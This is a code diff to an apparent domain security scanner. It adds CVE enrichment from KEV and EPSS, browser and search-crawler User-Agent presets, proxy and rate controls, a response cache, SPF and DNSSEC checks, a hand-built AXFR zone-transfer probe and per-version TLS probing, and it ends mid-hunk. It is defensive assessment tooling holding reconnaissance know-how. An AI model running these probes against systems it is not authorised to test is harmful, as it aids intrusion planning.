@@ -7,12 +7,13 @@ All scanning modules, separated from CLI/Web presentation.
 import os
 import socket
 import ssl
+import threading
 import concurrent.futures
 import re
 import ipaddress
 import json
 from datetime import datetime
-from urllib.parse import quote
+from urllib.parse import quote, urlsplit
 
 try:
     import requests
@@ -25,11 +26,177 @@ except ImportError:
 # UTILITIES
 # ═══════════════════════════════════════════════════════════════
 
+# ═══════════════════════════════════════════════════════════════
+# CVE ENRICHMENT: CISA KEV + FIRST EPSS
+# ═══════════════════════════════════════════════════════════════
+# CVSS says how bad a flaw is in theory. KEV says it is being exploited now;
+# EPSS gives the probability of exploitation in the next 30 days. Both feeds
+# are public and need no key. Every finding that carries a CVE gets both, and
+# findings are ordered KEV first, then EPSS, then severity.
+
+KEV_FEED_URL = "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json"
+EPSS_API_URL = "https://api.first.org/data/v1/epss"
+_CVE_RE = re.compile(r'^CVE-\d{4}-\d{4,}$', re.I)
+_KEV_MEM = {"t": 0, "data": None}
+_EPSS_MEM = {}
+_ENRICH_LOCK = threading.Lock()
+
+
+def _kev_catalog():
+    """{CVE: {date_added, ransomware, name}} from CISA, cached on disk for a day."""
+    import time as _t
+    with _ENRICH_LOCK:
+        if _KEV_MEM["data"] is not None and _t.time() - _KEV_MEM["t"] < 3600:
+            return _KEV_MEM["data"]
+        cache = os.path.join(os.path.expanduser("~"), ".kumo", "cache", "kev.json")
+        raw = None
+        try:
+            if os.path.exists(cache) and _t.time() - os.path.getmtime(cache) < 86400:
+                with open(cache) as fh:
+                    raw = json.load(fh)
+        except Exception:
+            raw = None
+        if raw is None:
+            r = req(KEV_FEED_URL, timeout=20)
+            if r is not None:
+                try:
+                    raw = r.json()
+                    os.makedirs(os.path.dirname(cache), exist_ok=True)
+                    with open(cache, "w") as fh:
+                        json.dump(raw, fh)
+                except Exception:
+                    raw = None
+        data = {}
+        for v in (raw or {}).get("vulnerabilities", []) or []:
+            cid = (v.get("cveID") or "").upper()
+            if cid:
+                data[cid] = {"date_added": v.get("dateAdded"),
+                             "ransomware": (v.get("knownRansomwareCampaignUse") or "").lower() == "known",
+                             "name": v.get("vulnerabilityName")}
+        _KEV_MEM.update({"t": _t.time(), "data": data if raw is not None else None})
+        return data
+
+
+def _epss_scores(cves):
+    """{CVE: (score, percentile)} from FIRST, in batches of 100, memoised."""
+    want = [c for c in {c.upper() for c in cves} if c not in _EPSS_MEM]
+    for i in range(0, len(want), 100):
+        batch = want[i:i + 100]
+        r = req(f"{EPSS_API_URL}?cve={','.join(batch)}", timeout=15)
+        got = {}
+        if r is not None:
+            try:
+                for row in (r.json() or {}).get("data", []) or []:
+                    got[row["cve"].upper()] = (float(row.get("epss", 0)), float(row.get("percentile", 0)))
+            except Exception:
+                pass
+        for c in batch:
+            _EPSS_MEM[c] = got.get(c)
+    return {c.upper(): _EPSS_MEM.get(c.upper()) for c in cves}
+
+
+def _collect_cves(obj, out):
+    """Every CVE id in a module result: finding 'cve' fields and cve/vuln lists."""
+    if isinstance(obj, dict):
+        for k, v in obj.items():
+            if k in ("cve", "cve_id") and isinstance(v, str) and _CVE_RE.match(v):
+                out.add(v.upper())
+            elif k in ("cves", "vulns") and isinstance(v, list):
+                for x in v:
+                    if isinstance(x, str) and _CVE_RE.match(x):
+                        out.add(x.upper())
+            else:
+                _collect_cves(v, out)
+    elif isinstance(obj, list):
+        for x in obj:
+            _collect_cves(x, out)
+
+
+_SEV_ORDER = {"critical": 0, "high": 1, "medium": 2, "low": 3, "info": 4}
+
+
+def enrich_result(result):
+    """
+    Add KEV/EPSS intelligence to a module result in place, and return it.
+
+    Findings with a CVE gain kev / kev_ransomware / epss / epss_percentile;
+    the result gains cve_intel {CVE: {...}} covering CVE lists too (Shodan).
+    A finding on KEV is raised to at least "high".
+    """
+    if not isinstance(result, dict) or os.environ.get("KUMO_NO_ENRICH"):
+        return result
+    cves = set()
+    _collect_cves(result, cves)
+    if not cves:
+        return result
+    try:
+        kev = _kev_catalog() or {}
+    except Exception:
+        kev = {}
+    try:
+        epss = _epss_scores(cves)
+    except Exception:
+        epss = {}
+    intel = {}
+    for c in sorted(cves):
+        e = epss.get(c)
+        intel[c] = {"kev": c in kev, "kev_ransomware": bool(kev.get(c, {}).get("ransomware")),
+                    "kev_added": kev.get(c, {}).get("date_added"),
+                    "epss": round(e[0], 5) if e else None,
+                    "epss_percentile": round(e[1], 4) if e else None}
+    result["cve_intel"] = intel
+
+    def _walk(obj):
+        if isinstance(obj, dict):
+            c = obj.get("cve")
+            if isinstance(c, str) and c.upper() in intel and ("severity" in obj or "name" in obj):
+                i = intel[c.upper()]
+                obj.update({"kev": i["kev"], "kev_ransomware": i["kev_ransomware"],
+                            "epss": i["epss"], "epss_percentile": i["epss_percentile"]})
+                if i["kev"] and _SEV_ORDER.get(obj.get("severity", "info"), 9) > 1:
+                    obj["severity"] = "high"
+            for v in obj.values():
+                _walk(v)
+        elif isinstance(obj, list):
+            for v in obj:
+                _walk(v)
+    _walk(result)
+    if isinstance(result.get("findings"), list):
+        if isinstance(result.get("severity_counts"), dict):
+            cnt = {}
+            for f in result["findings"]:
+                cnt[f.get("severity", "info")] = cnt.get(f.get("severity", "info"), 0) + 1
+            result["severity_counts"] = cnt
+        result["findings"].sort(key=lambda f: (not f.get("kev"), -(f.get("epss") or 0),
+                                               _SEV_ORDER.get(f.get("severity", "info"), 9)))
+    return result
+
+
 def clean_domain(d):
+    """
+    Turn what a user typed into a bare hostname, or None.
+    Accepts URLs, ports, paths, queries, user@, a trailing dot, upper case and
+    unicode names (sent as punycode). Every label: 1-63 letters, digits or
+    hyphens, not starting or ending with a hyphen. The TLD is letters (or xn--).
+    """
+    if not isinstance(d, str):
+        return None
     d = d.strip().lower()
-    d = re.sub(r'^https?://', '', d)
-    d = d.split('/')[0].split(':')[0]
-    if not re.match(r'^[a-zA-Z0-9]([a-zA-Z0-9\-]*[a-zA-Z0-9])?(\.[a-zA-Z]{2,})+$', d):
+    d = re.sub(r'^[a-z][a-z0-9+.\-]*://', '', d)
+    d = re.split(r'[/?#\\]', d, 1)[0]
+    d = d.rsplit('@', 1)[-1]
+    d = d.split(':')[0].strip().rstrip('.')
+    if not d:
+        return None
+    if not d.isascii():
+        try:
+            d = d.encode('idna').decode('ascii')
+        except Exception:
+            return None
+    if len(d) > 253:
+        return None
+    label = r'(?!-)[a-z0-9\-]{1,63}(?<!-)'
+    if not re.fullmatch(rf'(?:{label}\.)+(?:[a-z]{{2,63}}|xn--[a-z0-9\-]{{1,59}})', d):
         return None
     return d
 
@@ -45,6 +212,456 @@ def req(url, timeout=10, headers=None):
         return r if r.status_code == 200 else None
     except Exception:
         return None
+
+
+DEFAULT_UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36"
+
+UA_PRESETS = {
+    "chrome": DEFAULT_UA,
+    "firefox": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0",
+    "edge": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36 Edg/125.0.0.0",
+    "safari": "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Safari/605.1.15",
+    "chrome-linux": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36",
+    "android": "Mozilla/5.0 (Linux; Android 14; Pixel 8) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Mobile Safari/537.36",
+    "iphone": "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Mobile/15E148 Safari/604.1",
+    "googlebot": "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)",
+    "bingbot": "Mozilla/5.0 (compatible; bingbot/2.0; +http://www.bing.com/bingbot.htm)",
+    "curl": "curl/8.7.1",
+}
+
+_BROWSER_PRESETS = ("chrome", "firefox", "edge", "safari", "chrome-linux", "android", "iphone")
+_HEADER_NAME_RE = re.compile(r"^[!#$%&'*+.^_`|~0-9A-Za-z-]+$")
+_HTTP_PROFILES = {}
+_HTTP_PROFILES_LOCK = threading.Lock()
+
+
+def resolve_user_agent(value):
+    if not value:
+        return None
+    value = str(value).strip()
+    if not value:
+        return None
+    if "\r" in value or "\n" in value or "\x00" in value:
+        # a raw socket probe writes this straight into a request line
+        raise ValueError("Invalid User-Agent (control characters)")
+    key = value.lower()
+    if key == "random":
+        return "random"
+    return UA_PRESETS.get(key, value)
+
+
+def parse_headers(raw):
+    if not raw:
+        return {}
+    if isinstance(raw, dict):
+        items = list(raw.items())
+    else:
+        if isinstance(raw, str):
+            raw = raw.splitlines()
+        items = []
+        for line in raw:
+            line = str(line).strip()
+            if not line:
+                continue
+            if ":" not in line:
+                raise ValueError(f"Invalid header (expected 'Name: value'): {line}")
+            name, value = line.split(":", 1)
+            items.append((name, value))
+    headers = {}
+    for name, value in items:
+        name = str(name).strip()
+        value = "" if value is None else str(value).strip()
+        if not _HEADER_NAME_RE.match(name):
+            raise ValueError(f"Invalid header name: {name!r}")
+        if "\r" in value or "\n" in value:
+            raise ValueError(f"Invalid header value for {name}")
+        headers[name] = value
+    return headers
+
+
+def set_http_profile(domain, user_agent=None, headers=None):
+    headers = parse_headers(headers)
+    for name in list(headers):
+        if name.lower() == "user-agent":
+            user_agent = user_agent or headers.pop(name)
+    profile = {"user_agent": resolve_user_agent(user_agent), "headers": headers}
+    if not profile["user_agent"] and not profile["headers"]:
+        return None
+    token = object()
+    with _HTTP_PROFILES_LOCK:
+        _HTTP_PROFILES.setdefault(domain.lower(), []).append((token, profile))
+    return token
+
+
+def clear_http_profile(domain, token):
+    if token is None:
+        return
+    key = domain.lower()
+    with _HTTP_PROFILES_LOCK:
+        stack = [entry for entry in _HTTP_PROFILES.get(key, []) if entry[0] is not token]
+        if stack:
+            _HTTP_PROFILES[key] = stack
+        else:
+            _HTTP_PROFILES.pop(key, None)
+
+
+# ── Network options for traffic to the target: proxy, rate limit, timeout ──
+# Applied only to requests whose host is in scope (the target and its
+# subdomains), so a Burp proxy sees the scan and third-party APIs (crt.sh,
+# Shodan, KEV) are neither slowed down nor routed through it.
+# Options are kept per target, so two scans running at the same time (two
+# dashboard tabs) never share a proxy, a rate or a timeout.
+_NET = {"scope": set(), "proxy": None, "rate": None, "timeout": None, "last": 0.0, "targets": {}}
+_NET_LOCK = threading.Lock()
+
+SCOPE_EXCLUDE = set()
+
+
+def _excluded(host):
+    """True if host (or a parent of it) is on the out-of-scope list."""
+    h = (host or "").lower().rstrip(".")
+    return any(h == x or h.endswith("." + x) for x in SCOPE_EXCLUDE)
+
+
+def _positive(v):
+    """A finite number above 0, or None."""
+    try:
+        f = float(v)
+    except (TypeError, ValueError):
+        return None
+    return f if (f == f and f not in (float("inf"),) and f > 0) else None
+
+
+def set_network_options(domain, proxy=None, rate=None, timeout=None):
+    """Register a scan target and its network options. Returns an undo token."""
+    import itertools as _it
+    d = (domain or "").lower().rstrip(".")
+    with _NET_LOCK:
+        t = _NET["targets"].setdefault(d, {"refs": 0, "stack": [], "last": 0.0})
+        t["refs"] += 1
+        tok = (d, next(_NET_SEQ))
+        t["stack"].append((tok, {"proxy": proxy or None, "rate": _positive(rate), "timeout": _positive(timeout)}))
+        _NET["scope"].add(d)
+        _net_mirror()
+    return tok
+
+
+_NET_SEQ = __import__("itertools").count(1)
+
+
+def _net_mirror():
+    """Keep the old flat keys showing the newest options (read by older code and tests)."""
+    cur = {"proxy": None, "rate": None, "timeout": None}
+    for t in _NET["targets"].values():
+        if t["stack"]:
+            cur = t["stack"][-1][1]
+    _NET.update({"proxy": cur["proxy"], "rate": cur["rate"], "timeout": cur["timeout"]})
+
+
+def clear_network_options(token):
+    with _NET_LOCK:
+        d = token[0] if isinstance(token, tuple) else (token or "").lower()
+        t = _NET["targets"].get(d)
+        if t:
+            t["stack"] = [x for x in t["stack"] if x[0] != token] if isinstance(token, tuple) else t["stack"][:-1]
+            t["refs"] -= 1
+            if t["refs"] <= 0:
+                _NET["targets"].pop(d, None)
+                _NET["scope"].discard(d)
+        _net_mirror()
+
+
+def _net_target(host):
+    """The most specific registered target that covers host."""
+    host = (host or "").lower().rstrip(".")
+    best = None
+    for d in _NET["targets"]:
+        if (host == d or host.endswith("." + d)) and (best is None or len(d) > len(best)):
+            best = d
+    return best
+
+
+def _in_scope(host):
+    return _net_target(host) is not None
+
+
+def _apply_network_options(url, kwargs):
+    import time as _t
+    try:
+        host = urlsplit(str(url)).hostname
+    except ValueError:
+        return
+    hh = next((str(v).split(":")[0] for k, v in (kwargs.get("headers") or {}).items()
+               if str(k).lower() == "host"), None)
+    with _NET_LOCK:
+        d = _net_target(host) or (hh and _net_target(hh))
+        t = _NET["targets"].get(d) if d else None
+        if not t or not t["stack"]:
+            return
+        opts = t["stack"][-1][1]
+        wait = 0.0
+        if opts["rate"]:
+            gap = 1.0 / opts["rate"]
+            now = _t.time()
+            wait = t["last"] + gap - now
+            t["last"] = max(now, t["last"] + gap)
+    if opts["proxy"]:
+        kwargs["proxies"] = {"http": opts["proxy"], "https": opts["proxy"]}
+        kwargs["verify"] = False          # an intercepting proxy re-signs TLS
+    if opts["timeout"]:
+        kwargs["timeout"] = opts["timeout"]
+    if wait > 0:
+        _t.sleep(wait)
+
+
+def http_profile(host):
+    if not host or not _HTTP_PROFILES:
+        return None
+    host = host.lower().rstrip(".")
+    with _HTTP_PROFILES_LOCK:
+        for domain, stack in _HTTP_PROFILES.items():
+            if stack and (host == domain or host.endswith("." + domain)):
+                return stack[-1][1]
+    return None
+
+
+def profile_user_agent(host, default=DEFAULT_UA):
+    profile = http_profile(host)
+    ua = profile and profile["user_agent"]
+    if ua == "random":
+        import random
+        return UA_PRESETS[random.choice(_BROWSER_PRESETS)]
+    return ua or default
+
+
+def profile_headers(host):
+    profile = http_profile(host)
+    return dict(profile["headers"]) if profile else {}
+
+
+def _merge_profile_headers(host, headers):
+    from requests.structures import CaseInsensitiveDict
+    merged = CaseInsensitiveDict(profile_headers(host))
+    if headers:
+        merged.update(headers)
+    ua = profile_user_agent(host, default=None)
+    if ua:
+        merged["User-Agent"] = ua
+    return merged
+
+
+# ── Per-scan HTTP response cache ─────────────────────────────────────
+# Modules run in parallel and many of them start by fetching the same pages:
+# the homepage alone was fetched by more than ten modules per scan. While a
+# scan is running, GET and HEAD answers from the target (and its subdomains)
+# are kept for the rest of that scan, and requests that arrive while the same
+# request is already in flight wait for it instead of going out again.
+#
+# Only safe requests are shared: no body, not streamed. The key is method,
+# URL, params, redirect handling and the headers that change the answer. A
+# browser User-Agent and the Accept* headers are left out, so modules that use
+# different browser strings still share the homepage; a bot or tool UA, a
+# Cookie, a Host header or any custom header keeps its own entry. A module
+# that must see a fresh answer sends "X-Kumo-Fresh: 1" (stripped before
+# sending). _raw_get() bypasses the cache on purpose.
+_HCACHE = {}
+_HCACHE_LOCK = threading.Lock()
+_HCACHE_MAX = 6000
+_HCACHE_MAX_BODY = 8 * 1024 * 1024
+_HCACHE_SKIP_HEADERS = {"accept", "accept-encoding", "accept-language", "connection",
+                        "cache-control", "pragma", "upgrade-insecure-requests"}
+_BROWSER_UA_RE = re.compile(r"^Mozilla/5\.0 \((?:Windows|Macintosh|X11|Linux|iPhone|iPad)", re.I)
+
+
+def http_cache_begin(domain):
+    """Start sharing responses for a scan of `domain`. Returns the token for http_cache_end."""
+    d = (domain or "").lower()
+    with _HCACHE_LOCK:
+        entry = _HCACHE.get(d)
+        if entry:
+            entry["refs"] += 1
+        else:
+            _HCACHE[d] = {"refs": 1, "store": {}, "inflight": {}, "hits": 0, "misses": 0, "shared": 0}
+    return d
+
+
+def http_cache_end(token):
+    with _HCACHE_LOCK:
+        entry = _HCACHE.get(token)
+        if entry:
+            entry["refs"] -= 1
+            if entry["refs"] <= 0:
+                _HCACHE.pop(token, None)
+
+
+def http_cache_stats(domain):
+    """{hits, misses, shared, entries} for a running scan, or None."""
+    with _HCACHE_LOCK:
+        e = _HCACHE.get((domain or "").lower())
+        return None if not e else {"hits": e["hits"], "misses": e["misses"],
+                                   "shared": e["shared"], "entries": len(e["store"])}
+
+
+def _hcache_scope(host):
+    host = (host or "").lower().rstrip(".")
+    for d in list(_HCACHE):
+        dh = d.split(":")[0]
+        if host == dh or host.endswith("." + dh):
+            return _HCACHE.get(d)
+    return None
+
+
+def _hcache_key(method, url, kwargs):
+    hk = []
+    for k, v in (kwargs.get("headers") or {}).items():
+        kl = str(k).lower()
+        if kl in _HCACHE_SKIP_HEADERS:
+            continue
+        if kl == "user-agent" and _BROWSER_UA_RE.match(str(v or "")) and "bot" not in str(v).lower():
+            continue
+        hk.append((kl, str(v)))
+    params = kwargs.get("params")
+    try:
+        params = tuple(sorted(params.items())) if isinstance(params, dict) else repr(params)
+    except Exception:
+        params = repr(params)
+    return (method, str(url), params, bool(kwargs.get("allow_redirects", True)),
+            tuple(sorted(hk)), repr(kwargs.get("cookies")))
+
+
+def _hcache_copy(resp):
+    import copy as _copy
+    try:
+        return _copy.copy(resp)
+    except Exception:
+        return resp
+
+
+# ── Results one module hands to another in the same scan ─────────────
+# The control panel module reuses the port scan instead of connecting to the
+# same ports again. The runner announces what will be published (expect), the
+# producer publishes it (put), the consumer waits for it only if it was
+# announced (get). Nothing announced means "run it yourself".
+_SHARED = {}
+_SHARED_LOCK = threading.Lock()
+
+
+def shared_expect(key, domain):
+    """Announce that a value will be put. A slot still waiting (another scan of
+    the same domain is running) is shared instead of replaced, so its waiters
+    are never orphaned."""
+    with _SHARED_LOCK:
+        k = (key, (domain or "").lower())
+        cur = _SHARED.get(k)
+        if cur and not cur["event"].is_set():
+            return
+        _SHARED[k] = {"event": threading.Event(), "value": None}
+
+
+def shared_put(key, domain, value):
+    with _SHARED_LOCK:
+        e = _SHARED.get((key, (domain or "").lower()))
+    if e:
+        e["value"] = value
+        e["event"].set()
+
+
+def shared_get(key, domain, timeout=600):
+    with _SHARED_LOCK:
+        e = _SHARED.get((key, (domain or "").lower()))
+    if not e:
+        return None
+    e["event"].wait(timeout)
+    return e["value"]
+
+
+def shared_reset(domain):
+    """Drop finished slots of a domain. Slots still waiting belong to a running scan and stay."""
+    d = (domain or "").lower()
+    with _SHARED_LOCK:
+        for k in [k for k in _SHARED if k[1] == d and _SHARED[k]["event"].is_set()]:
+            _SHARED.pop(k, None)
+
+
+
+if HAS_REQUESTS:
+    _orig_session_request = requests.sessions.Session.request
+
+    def _profile_target(url, headers):
+        try:
+            host = urlsplit(str(url)).hostname
+        except ValueError:
+            host = None
+        if http_profile(host):
+            return host
+        for name, value in (headers or {}).items():
+            if str(name).lower() == "host" and value:
+                host = str(value).split(":")[0]
+                return host if http_profile(host) else None
+        return None
+
+    def _send(self, method, url, kwargs):
+        if _NET["scope"]:
+            _apply_network_options(url, kwargs)
+        return _orig_session_request(self, method, url, **kwargs)
+
+    def _profiled_session_request(self, method, url, **kwargs):
+        if _HTTP_PROFILES:
+            target = _profile_target(url, kwargs.get("headers"))
+            if target:
+                kwargs["headers"] = _merge_profile_headers(target, kwargs.get("headers"))
+        hdrs = kwargs.get("headers") or {}
+        fresh = [k for k in hdrs if str(k).lower() == "x-kumo-fresh"]
+        if fresh:
+            hdrs = {k: v for k, v in hdrs.items() if str(k).lower() != "x-kumo-fresh"}
+            kwargs["headers"] = hdrs
+        m = str(method).upper()
+        if (not _HCACHE or fresh or m not in ("GET", "HEAD") or kwargs.get("stream")
+                or kwargs.get("data") or kwargs.get("json") or kwargs.get("files")):
+            return _send(self, method, url, kwargs)
+        try:
+            host = urlsplit(str(url)).hostname
+        except ValueError:
+            host = None
+        scope = _hcache_scope(host)
+        if scope is None:
+            return _send(self, method, url, kwargs)
+        key = _hcache_key(m, url, kwargs)
+        with _HCACHE_LOCK:
+            hit = scope["store"].get(key)
+            if hit is not None:
+                scope["hits"] += 1
+                return _hcache_copy(hit)
+            ev = scope["inflight"].get(key)
+            leader = ev is None
+            if leader:
+                ev = threading.Event()
+                scope["inflight"][key] = ev
+        if not leader:
+            ev.wait(60)
+            with _HCACHE_LOCK:
+                hit = scope["store"].get(key)
+                if hit is not None:
+                    scope["shared"] += 1
+                    return _hcache_copy(hit)
+            return _send(self, method, url, kwargs)       # the first one failed: go ourselves
+        try:
+            resp = _send(self, method, url, kwargs)
+            try:
+                size = len(resp.content or b"")
+            except Exception:
+                size = _HCACHE_MAX_BODY + 1
+            with _HCACHE_LOCK:
+                scope["misses"] += 1
+                if size <= _HCACHE_MAX_BODY and len(scope["store"]) < _HCACHE_MAX:
+                    scope["store"][key] = resp
+            return _hcache_copy(resp)
+        finally:
+            with _HCACHE_LOCK:
+                scope["inflight"].pop(key, None)
+            ev.set()
+
+    requests.sessions.Session.request = _profiled_session_request
 
 
 def dns_query(domain, qtype):
@@ -533,7 +1150,176 @@ def scan_dns(domain):
         "A" if score >= 8 else "B" if score >= 6 else "C" if score >= 4
         else "D" if score >= 2 else "F")
 
+    # ── SPF DNS-lookup budget, DNSSEC, zone transfer ──────────────────────
+    findings = []
+    if spf["found"] and spf.get("record"):
+        try:
+            n, chain = _spf_lookup_count(domain)
+            spf["lookups"] = n
+            spf["lookup_chain"] = chain[:30]
+            if n > 10:
+                findings.append({"name": f"SPF needs {n} DNS lookups (limit is 10)", "severity": "medium",
+                                 "detail": "Receivers stop after 10 lookups and return PermError, so SPF "
+                                           "fails for every message (RFC 7208 4.6.4). Flatten or drop includes."})
+        except Exception:
+            pass
+    try:
+        results["dnssec"] = _dnssec_status(domain)
+        if results["dnssec"]["state"] == "unsigned":
+            findings.append({"name": "DNSSEC not enabled", "severity": "info",
+                             "detail": "No DS record at the parent zone: answers for this domain are not signed."})
+    except Exception:
+        pass
+    try:
+        ns_hosts = [(a.get("data") or "").rstrip(".") for a in raw.get("rec_NS", []) if a.get("type") == 2]
+        results["zone_transfer"] = _axfr_check(domain, ns_hosts[:6])
+        for z in results["zone_transfer"]:
+            if z["allowed"]:
+                findings.append({"name": f"Zone transfer (AXFR) allowed by {z['ns']}", "severity": "high",
+                                 "detail": f"{z['ns']} hands the whole zone to anyone: {z['records']} records "
+                                           f"in the first message, including every hostname.",
+                                 "sample": z.get("sample", [])[:15]})
+    except Exception:
+        pass
+    results["findings"] = findings
     return results
+
+
+def _spf_lookup_count(domain, _depth=0, _seen=None):
+    """
+    DNS lookups an SPF evaluation of `domain` costs (RFC 7208 4.6.4).
+
+    include, a, mx, ptr, exists and redirect each cost one, and includes and
+    redirects are followed. Returns (count, chain).
+    """
+    _seen = _seen if _seen is not None else set()
+    if domain in _seen or _depth > 10:
+        return 0, []
+    _seen.add(domain)
+    spf = next((t for t in _txt_values(dns_query(domain, "TXT") or [])
+                if t.lower().startswith("v=spf1")), None)
+    if not spf:
+        return 0, []
+    count, chain = 0, []
+    for tok in spf.split()[1:]:
+        t = tok.lstrip("+-~?").lower()
+        mech = re.split(r'[:=/]', t, 1)[0]
+        if mech in ("include", "redirect"):
+            target = t.split(":", 1)[1] if mech == "include" and ":" in t else t.split("=", 1)[-1]
+            count += 1
+            chain.append(f"{domain} -> {mech}:{target}")
+            sub, subchain = _spf_lookup_count(target, _depth + 1, _seen)
+            count += sub
+            chain += subchain
+        elif mech in ("a", "mx", "ptr", "exists"):
+            count += 1
+            chain.append(f"{domain} -> {mech}")
+    return count, chain
+
+
+def _dnssec_status(domain):
+    """signed (DS at the parent and DNSKEY present), partial, or unsigned."""
+    ds, st1 = dns_query_ex(domain, "DS")
+    key, st2 = dns_query_ex(domain, "DNSKEY")
+    has_ds = any(a.get("type") == 43 for a in ds or [])
+    has_key = any(a.get("type") == 48 for a in key or [])
+    if st1 == "error" and st2 == "error":
+        state = "unknown"
+    elif has_ds and has_key:
+        state = "signed"
+    elif has_key:
+        state = "partial"   # keys published but no DS: the chain of trust is broken
+    else:
+        state = "unsigned"
+    return {"state": state, "ds": has_ds, "dnskey": has_key}
+
+
+def _axfr_check(domain, nameservers, timeout=6, port=53):
+    """
+    Ask each nameserver for a zone transfer (AXFR) over TCP.
+
+    A minimal hand-built query, so no extra dependency. Only the first reply
+    message is read: enough to tell "refused" from "here is the zone".
+    """
+    import struct, random as _rnd
+    out = []
+
+    def qname(n):
+        return b"".join(bytes([len(p)]) + p.encode() for p in n.strip(".").split(".")) + b"\x00"
+
+    def skip_name(buf, i):
+        while True:
+            l = buf[i]
+            if l == 0:
+                return i + 1
+            if l & 0xC0 == 0xC0:
+                return i + 2
+            i += l + 1
+
+    def read_name(buf, i, depth=0):
+        labels = []
+        while depth < 20:
+            l = buf[i]
+            if l == 0:
+                break
+            if l & 0xC0 == 0xC0:
+                ptr = ((l & 0x3F) << 8) | buf[i + 1]
+                labels.append(read_name(buf, ptr, depth + 1))
+                break
+            labels.append(buf[i + 1:i + 1 + l].decode("ascii", "replace"))
+            i += l + 1
+        return ".".join(x for x in labels if x)
+
+    for ns in nameservers:
+        res = {"ns": ns, "allowed": False, "records": 0, "sample": []}
+        ips = _host_ips(ns)
+        if not ips:
+            res["error"] = "nameserver does not resolve"
+            out.append(res)
+            continue
+        tid = _rnd.randint(0, 65535)
+        msg = struct.pack(">HHHHHH", tid, 0, 1, 0, 0, 0) + qname(domain) + struct.pack(">HH", 252, 1)
+        try:
+            with socket.create_connection((ips[0], port), timeout=timeout) as s:
+                s.sendall(struct.pack(">H", len(msg)) + msg)
+                hdr = b""
+                while len(hdr) < 2:
+                    chunk = s.recv(2 - len(hdr))
+                    if not chunk:
+                        break
+                    hdr += chunk
+                if len(hdr) < 2:
+                    raise OSError("no reply")
+                ln = struct.unpack(">H", hdr)[0]
+                buf = b""
+                while len(buf) < ln:
+                    chunk = s.recv(ln - len(buf))
+                    if not chunk:
+                        break
+                    buf += chunk
+            _id, flags, qd, an, _ns, _ar = struct.unpack(">HHHHHH", buf[:12])
+            rcode = flags & 0xF
+            if rcode == 0 and an > 0:
+                res["allowed"] = True
+                res["records"] = an
+                i = 12
+                for _ in range(qd):
+                    i = skip_name(buf, i) + 4
+                names = set()
+                for _ in range(min(an, 200)):
+                    nm = read_name(buf, i)
+                    i = skip_name(buf, i)
+                    rdlen = struct.unpack(">H", buf[i + 8:i + 10])[0]
+                    i += 10 + rdlen
+                    if nm:
+                        names.add(nm)
+                res["sample"] = sorted(names)[:40]
+            else:
+                res["rcode"] = rcode
+        except Exception as e:
+            res["error"] = str(e)[:60]
+        out.append(res)
+    return out
 
 
 # ═══════════════════════════════════════════════════════════════
@@ -698,6 +1484,50 @@ def scan_whois(domain):
 # MODULE: SSL
 # ═══════════════════════════════════════════════════════════════
 
+def _tls_protocol_support(host, port=443, timeout=6):
+    """
+    {version: accepted | refused | untested} for TLS 1.0 to 1.3.
+
+    "untested" means the local OpenSSL build cannot offer that version at all
+    (many distributions compile TLS 1.0/1.1 out), so nothing is claimed.
+    """
+    out = {}
+    versions = [("TLSv1", getattr(ssl.TLSVersion, "TLSv1", None)),
+                ("TLSv1.1", getattr(ssl.TLSVersion, "TLSv1_1", None)),
+                ("TLSv1.2", getattr(ssl.TLSVersion, "TLSv1_2", None)),
+                ("TLSv1.3", getattr(ssl.TLSVersion, "TLSv1_3", None))]
+    for name, ver in versions:
+        if ver is None:
+            out[name] = "untested"
+            continue
+        try:
+            ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+            ctx.check_hostname = False
+            ctx.verify_mode = ssl.CERT_NONE
+            if name in ("TLSv1", "TLSv1.1"):
+                try:
+                    ctx.set_ciphers("DEFAULT:@SECLEVEL=0")
+                except ssl.SSLError:
+                    pass
+            ctx.minimum_version = ver
+            ctx.maximum_version = ver
+        except (ValueError, ssl.SSLError):
+            out[name] = "untested"
+            continue
+        try:
+            with socket.create_connection((host, port), timeout=timeout) as sock:
+                with ctx.wrap_socket(sock, server_hostname=host) as s:
+                    out[name] = "accepted" if s.version() == name else "refused"
+        except ssl.SSLError as e:
+            msg = str(e).upper()
+            out[name] = "untested" if ("NO_PROTOCOLS_AVAILABLE" in msg or "NO PROTOCOLS AVAILABLE" in msg
+                                       or "UNSUPPORTED_PROTOCOL" in msg and "ALERT" not in msg
+                                       and "VERSION" not in msg) else "refused"
+        except (OSError, socket.timeout):
+            out[name] = "refused"
+    return out
+
+
 def scan_ssl(domain):
     # A security scanner must still be able to inspect a certificate that fails
     # validation — self-signed, expired, or hostname-mismatched certs are
@@ -775,7 +1605,17 @@ def scan_ssl(domain):
         if proto in ("TLSv1", "TLSv1.1", "SSLv3"):
             issues.append({"issue": f"Obsolete protocol negotiated ({proto})", "severity": "high"})
 
+        # The handshake above picks the NEWEST protocol both sides speak, so a
+        # server that still accepts TLS 1.0 next to TLS 1.3 looked clean. Offer
+        # each old version on its own and see whether the server takes it.
+        protocols = _tls_protocol_support(domain)
+        for ver, state in protocols.items():
+            if state == "accepted" and ver in ("TLSv1", "TLSv1.1"):
+                issues.append({"issue": f"Server still accepts {ver.replace('TLSv1', 'TLS 1.0') if ver == 'TLSv1' else 'TLS 1.1'}",
+                               "severity": "medium"})
+
         return {
+            "protocols": protocols,
             "common_name": subj.get("commonName", "N/A"),
             "issuer": iss.get("organizationName", "N/A"),
             "issuer_cn": iss.get("commonName", "N/A"),
@@ -801,13 +1641,9 @@ def scan_ssl(domain):
 # ═══════════════════════════════════════════════════════════════
 
 def scan_crtsh(domain):
-    r = req(f"https://crt.sh/?q=%.{domain}&output=json", timeout=25)
